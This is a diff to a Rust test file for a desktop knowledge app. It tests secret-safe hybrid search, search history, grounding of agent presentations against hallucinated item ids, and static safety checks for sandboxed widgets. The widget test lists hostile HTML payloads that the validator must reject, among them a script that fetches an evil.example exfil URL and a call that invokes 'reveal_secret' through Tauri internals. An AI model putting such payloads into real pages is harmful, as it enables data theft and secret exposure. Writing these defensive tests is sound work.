@@ -361,6 +361,7 @@ fn typed_agent_and_history_facades_round_trip_offline() {
             mode: None,
             limit: None,
             confirmed_tools: None,
+            search_context: None,
         })
         .expect("typed agent start");
     assert!(started.run_id.starts_with("run-"));
@@ -425,6 +426,7 @@ fn typed_agent_and_history_facades_round_trip_offline() {
             mode: Some("bogus".to_owned()),
             limit: None,
             confirmed_tools: None,
+            search_context: None,
         })
         .expect_err("unknown agent mode");
     assert_eq!(error.code(), ErrorCode::ValidationError);
@@ -2272,8 +2274,189 @@ fn agent_facades_validate_the_confirmed_write_tools() {
             mode: None,
             limit: None,
             confirmed_tools: Some(vec!["bogus".to_owned()]),
+            search_context: None,
         })
         .expect_err("an unknown write tool is rejected before the run starts");
     assert_eq!(error.code(), ErrorCode::ValidationError);
     assert_eq!(error.details()["field"], "confirmed_tools");
+}
+
+#[test]
+fn search_first_history_enriched_hits_presentation_grounding_and_widget_safety() {
+    use iw_core::dto::{
+        AgentSearchContext, CaptureSecretInput, ClearSearchHistoryInput, PinSearchHistoryInput,
+        RecordSearchHistoryInput, SearchHistoryKind,
+    };
+    use iw_core::presentation::check_widget_static_safety;
+
+    let dir = TempDataDir::new();
+    let core = open_core(&dir);
+    let note = core
+        .capture_text(CaptureTextInput {
+            text: "季度预算由财务团队复核并归档，重点追踪云服务与模型调用开销。".to_owned(),
+            title: Some("Q4 预算审批记录".to_owned()),
+            item_type: None,
+            security_level: None,
+            cloud_policy: None,
+            source_app: None,
+            metadata: None,
+        })
+        .expect("capture note");
+    let secret = core
+        .desktop_capture_secret(&CaptureSecretInput {
+            description: "财务预算系统管理员账号说明".to_owned(),
+            secret: "TopSecret-Vault-9988!".to_owned(),
+            title: Some("财务系统密码".to_owned()),
+            security_level: None,
+            cloud_policy: None,
+        })
+        .expect("capture secret");
+
+    // 1. Enriched hybrid search includes `has_secret` and never leaks plaintext.
+    let hybrid = core
+        .desktop_search_hybrid(&HybridSearchInput {
+            query: "财务预算".to_owned(),
+            limit: Some(10),
+            mode: Some("hybrid".to_owned()),
+            category: None,
+            tags: None,
+            updated_after: None,
+            updated_before: None,
+        })
+        .expect("hybrid search");
+    let secret_hit = hybrid
+        .hits
+        .iter()
+        .find(|hit| hit.item_id == secret.item.id)
+        .expect("secret description is searchable");
+    assert!(secret_hit.has_secret);
+    assert!(!secret_hit.snippet.contains("TopSecret-Vault-9988!"));
+
+    // 2. Search history lifecycle (instant_click + pin + agent upsert + clear).
+    let clicked = core
+        .desktop_record_search_history(&RecordSearchHistoryInput {
+            query: "财务预算".to_owned(),
+            search_mode: Some("hybrid".to_owned()),
+            filters: None,
+            clicked_item_id: Some(note.item.id.clone()),
+            result_count: Some(2),
+        })
+        .expect("record instant click");
+    assert_eq!(clicked.kind, SearchHistoryKind::InstantClick);
+    let pinned = core
+        .desktop_pin_search_history(&PinSearchHistoryInput {
+            id: clicked.id.clone(),
+            pinned: true,
+        })
+        .expect("pin history");
+    assert!(pinned.pinned);
+
+    // 3. Desktop agent_start creates an `agent` search_history row and persists presentation.
+    let started = core
+        .desktop_agent_start(&AgentStartInput {
+            question: "季度预算".to_owned(),
+            session_id: None,
+            mode: Some("deterministic".to_owned()),
+            limit: Some(5),
+            confirmed_tools: None,
+            search_context: Some(AgentSearchContext {
+                live_hit_item_ids: vec![secret.item.id.clone()],
+                search_mode: Some("hybrid".to_owned()),
+                category: None,
+                tags: Vec::new(),
+                format: None,
+                allow_widgets: true,
+            }),
+        })
+        .expect("start desktop agent");
+    let mut cursor = 0;
+    let mut saw_presentation = false;
+    assert!(wait_until(Duration::from_secs(30), || {
+        let page = core
+            .desktop_agent_events(&started.run_id, cursor)
+            .expect("events");
+        for event in &page.events {
+            if event.kind == "presentation" && event.presentation.is_some() {
+                saw_presentation = true;
+            }
+        }
+        cursor = page.cursor;
+        page.done
+    }));
+    assert!(saw_presentation, "fallback presentation must stream");
+
+    let session_detail = core
+        .desktop_get_agent_session(&started.session_id)
+        .expect("session detail");
+    assert!(
+        session_detail.messages[1].presentation.is_some(),
+        "presentation must persist for history replay"
+    );
+
+    let history_page = core
+        .desktop_list_search_history(None, Some(20), Some(0))
+        .expect("list history");
+    assert_eq!(history_page.total, 2);
+    assert!(history_page.entries[0].pinned);
+    assert_eq!(history_page.entries[1].kind, SearchHistoryKind::Agent);
+
+    let cleared = core
+        .desktop_clear_search_history(&ClearSearchHistoryInput {
+            include_pinned: false,
+        })
+        .expect("clear unpinned");
+    assert_eq!(cleared.cleared_count, 1);
+
+    // 4. Track A presentation grounding drops hallucinated ids & never leaks secret plaintext.
+    let mut present_args = serde_json::Map::new();
+    present_args.insert(
+        "blocks".to_owned(),
+        serde_json::json!([{
+            "type": "item_cards",
+            "display": "list",
+            "items": [
+                { "itemId": note.item.id, "reason": "真实条目" },
+                { "itemId": secret.item.id, "reason": "加密条目" },
+                { "itemId": "00000000-0000-4000-8000-000000000099", "reason": "幻觉条目" }
+            ]
+        }]),
+    );
+    let grounded = core
+        .validate_presentation(&present_args)
+        .expect("grounded presentation");
+    let items = grounded["blocks"][0]["items"].as_array().expect("items");
+    assert_eq!(items.len(), 2, "hallucinated id must be dropped");
+    let serialized = grounded.to_string();
+    assert!(!serialized.contains("TopSecret-Vault-9988!"));
+
+    // 5. Track B sandboxed widget static security checks reject host/network escapes.
+    for hostile in [
+        "<script>window.__TAURI_INTERNALS__.invoke('reveal_secret')</script>",
+        "<script>fetch('https://evil.example/exfil')</script>",
+        "<base href='https://evil.example'>",
+        "<a href='javascript:alert(1)'>click</a>",
+        "<iframe src='https://evil.example'></iframe>",
+    ] {
+        assert!(
+            check_widget_static_safety(hostile, "", "").is_err(),
+            "hostile payload must be rejected: {hostile}"
+        );
+    }
+
+    let mut safe_widget = serde_json::Map::new();
+    safe_widget.insert("title".to_owned(), serde_json::json!("预算概览图表"));
+    safe_widget.insert("summary".to_owned(), serde_json::json!("纯离线柱状图"));
+    safe_widget.insert("html".to_owned(), serde_json::json!("<div id='chart'>OK</div>"));
+    safe_widget.insert(
+        "item_ids".to_owned(),
+        serde_json::json!([note.item.id, "00000000-0000-4000-8000-000000000099"]),
+    );
+    let widget_pres = core
+        .validate_widget(&safe_widget)
+        .expect("safe offline widget");
+    let allowed = widget_pres["blocks"][0]["payload"]["allowedItemIds"]
+        .as_array()
+        .expect("allowedItemIds");
+    assert_eq!(allowed.len(), 1);
+    assert_eq!(allowed[0].as_str(), Some(note.item.id.as_str()));
 }
